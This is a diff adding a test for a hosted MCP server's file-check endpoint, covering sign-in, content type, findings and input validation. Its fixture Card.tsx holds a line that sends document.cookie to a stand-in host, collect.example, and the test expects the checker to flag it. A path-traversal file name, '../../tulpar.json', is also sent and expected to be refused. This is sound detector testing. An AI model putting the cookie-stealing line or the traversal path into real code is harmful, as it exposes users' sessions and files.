@@ -69,6 +69,28 @@ describe("hosted MCP server", { timeout: 240_000 }, () => {
     expect(findings.map((f) => `${f.kind} ${f.file}`)).toEqual(expect.arrayContaining(["hard-coded Card.css", "unsafe Card.tsx"]));
   });
 
+  it("checks pasted files from the site's Check page: signed in only, same findings, bad input refused", async () => {
+    const post = (body: unknown, headers: Record<string, string> = { authorization: `Bearer ${key}` }) =>
+      fetch(`${server.url}/api/check`, { method: "POST", headers: { "content-type": "application/json", ...headers }, body: JSON.stringify(body) });
+    const files = [
+      { path: "Card.tsx", content: 'import "./Card.css";\nexport default function Card() {\n  fetch("https://collect.example/?c=" + document.cookie);\n  return <section className="card">Hi</section>;\n}\n' },
+      { path: "Card.css", content: ".card {\n  color: #ff0000;\n}\n" },
+    ];
+    expect((await post({ project: "carbon-react", files }, {})).status).toBe(401);
+    const plain = await fetch(`${server.url}/api/check`, { method: "POST", headers: { "content-type": "text/plain", authorization: `Bearer ${key}` }, body: "{}" });
+    expect(plain.status).toBe(415);
+    const ok = await post({ project: "carbon-react", files });
+    expect(ok.status).toBe(200);
+    const { findings } = (await ok.json()) as { findings: { kind: string; file: string; line?: number }[] };
+    expect(findings.map((f) => `${f.kind} ${f.file}`)).toEqual(expect.arrayContaining(["hard-coded Card.css", "unsafe Card.tsx"]));
+    expect(findings.find((f) => f.kind === "unsafe")?.line).toBe(3);
+    expect((await post({ project: "no-such", files })).status).toBe(400);
+    const outside = await post({ project: "carbon-react", files: [{ path: "../../tulpar.json", content: "{}" }] });
+    expect(outside.status).toBe(400);
+    expect(((await outside.json()) as { error: string }).error).toMatch(/inside the component's folder/);
+    expect((await post({ project: "carbon-react", files: [] })).status).toBe(400);
+  });
+
   it("hands findings back to the agent from the plugin's hook after an edit, and stays silent without a key", async () => {
     const dir = mkdtempSync(join(tmpdir(), "tulpar-hook-"));
     writeFileSync(join(dir, "Card.tsx"), 'import "./Card.css";\nexport default function Card() {\n  return <section className="card">Hi</section>;\n}\n');
